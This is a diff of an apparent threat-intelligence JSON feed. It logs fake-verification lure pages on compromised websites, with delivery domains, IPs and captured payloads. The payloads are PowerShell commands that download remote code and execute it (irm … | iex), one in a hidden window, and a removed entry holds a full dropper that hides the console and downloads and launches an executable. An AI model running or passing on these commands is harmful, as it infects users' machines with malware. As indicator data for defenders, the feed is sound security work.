@@ -1,5 +1,101 @@
 [
   {
+    "UrlDomain": "slotemerald.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88"
+    ],
+    "IP": [
+      "172.67.152.118"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/j4fIAy0ZPt8xh_cJ=abe437cbf68fec88"
+    ],
+    "ReportId": "cmx247pht03ir0omlmdaebhdq",
+    "ScannedAt": "2026-11-29T17:30:37.452000+00:00"
+  },
+  {
+    "UrlDomain": "smartincomeonline.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0"
+    ],
+    "IP": [
+      "198.54.125.249"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/jBNLEZ0HgSEy5_N_=f105291a17d476c0"
+    ],
+    "ReportId": "cmx246mo503h80omloymzwh99",
+    "ScannedAt": "2026-11-29T17:29:47.136000+00:00"
+  },
+  {
+    "UrlDomain": "rawdacemetery.com",
+    "DeliveryUrl": [
+      "fauilinga.icu"
+    ],
+    "PayloadUrl": [
+      "https://fauilinga.icu/tagSdj_i8rdA6aMN=3b43dcb913814364"
+    ],
+    "IP": [
+      "192.124.249.133"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://fauilinga[.]icu/tagSdj_i8rdA6aMN=3b43dcb913814364' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://fauilinga.icu/tagSdj_i8rdA6aMN=3b43dcb913814364"
+    ],
+    "ReportId": "cmx244yfq03g60omlpf7uesof",
+    "ScannedAt": "2026-11-29T17:28:29.088000+00:00"
+  },
+  {
+    "UrlDomain": "dailvion.click",
+    "DeliveryUrl": [
+      "clk22.rest"
+    ],
+    "PayloadUrl": [
+      "https://clk22.rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [],
+    "Payload": "irm 'https://clk22[.]rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8' | iex;",
+    "ResolvedDownloadUrl": [
+      "https://clk22.rest/SdkPxq_zyVjqh6EH=96f650bedb88fdc8"
+    ],
+    "ReportId": "cmx244gvt03ev0oml1jlyvox0",
+    "ScannedAt": "2026-11-29T17:28:06.290000+00:00"
+  },
+  {
+    "UrlDomain": "matnesscoffee.com",
+    "DeliveryUrl": [
+      "codes-veri.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app"
+    ],
+    "PayloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win"
+    ],
+    "IP": [
+      "89.116.147.46"
+    ],
+    "Related": [],
+    "Payload": "powershell -w h \"iex(irm \\'fingerprint-veri[.]info/d8fc26fb3c8ae49a\\'); Start-Sleep -Seconds 30\"; exit",
+    "ResolvedDownloadUrl": [],
+    "ReportId": "cmx23xm3o037u0oml286cojos",
+    "ScannedAt": "2026-11-29T17:22:46.474000+00:00"
+  },
+  {
     "UrlDomain": "www.bocugenova.it",
     "DeliveryUrl": [
       "codes-veri.beer"
@@ -2179,44 +2275,5 @@
     ],
     "ReportId": "cmwxzqwn00fsp0omlt2fpw17t",
     "ScannedAt": "2026-11-26T20:14:30.408000+00:00"
-  },
-  {
-    "UrlDomain": "www.nytenymalagasy.com",
-    "DeliveryUrl": [],
-    "PayloadUrl": [],
-    "IP": [
-      "31.207.34.134"
-    ],
-    "Related": [
-      {
-        "Value": "gitlab.com",
-        "Type": "payload download"
-      }
-    ],
-    "Payload": "IRM gitlab[.]com/nova-84e1-18b2b/5500-e4c4-44c7-84d6-987c6ab00aba/-/raw/main/abb8-52e04871081f?ref_type=heads | IEX",
-    "ResolvedDownloadUrl": [
-      "https://gitlab.com/nova-84e1-18b2b/5500-e4c4-44c7-84d6-987c6ab00aba/-/raw/main/abb8-52e04871081f?ref_type=heads"
-    ],
-    "ReportId": "cmwxtokrh0fqu0omlscdxk3zw",
-    "ScannedAt": "2026-11-26T17:24:43.995000+00:00"
-  },
-  {
-    "UrlDomain": "bmlh.org",
-    "DeliveryUrl": [
-      "friendsoftorreabbey.com"
-    ],
-    "PayloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "IP": [
-      "66.29.141.224"
-    ],
-    "Related": [],
-    "Payload": "$url = \"https://friendsoftorreabbey[.]com/32b\";\n$filename = \"Franz.exe\";\n$path = $env:TEMP;\n$archive = Join-Path $path \"G4spHKbT.zip\";\n$filepath = Join-Path $path $filename;\n$signature = @\"\nusing System;\nusing System.Runtime.InteropServices;\npublic class Win32 {\n\t[DllImport(\"kernel32.dll\")]\n\tpublic static extern IntPtr GetConsoleWindow();\n\t[DllImport(\"user32.dll\")]\n\tpublic static extern bool ShowWindow(IntPtr hWnd, int nCmdShow);\n}\n\"@;\nAdd-Type $signature;\n$hwnd = [Win32]::GetConsoleWindow();\nif($hwnd -ne [IntPtr]::Zero)\n{\n\t[Win32]::ShowWindow($hwnd, 0);\n}\nNew-Item -Path $path -ItemType Directory -Force;\ncurl $url -o $archive;\nExpand-Archive -Path $archive -DestinationPath $path -Force;\nRemove-Item $archive -Force;\nStart-Process $filepath;\nexit",
-    "ResolvedDownloadUrl": [
-      "https://friendsoftorreabbey.com/32b"
-    ],
-    "ReportId": "cmwxt8pqd0fpp0omltjnqpdwu",
-    "ScannedAt": "2026-11-26T17:12:23.951000+00:00"
   }
 ]
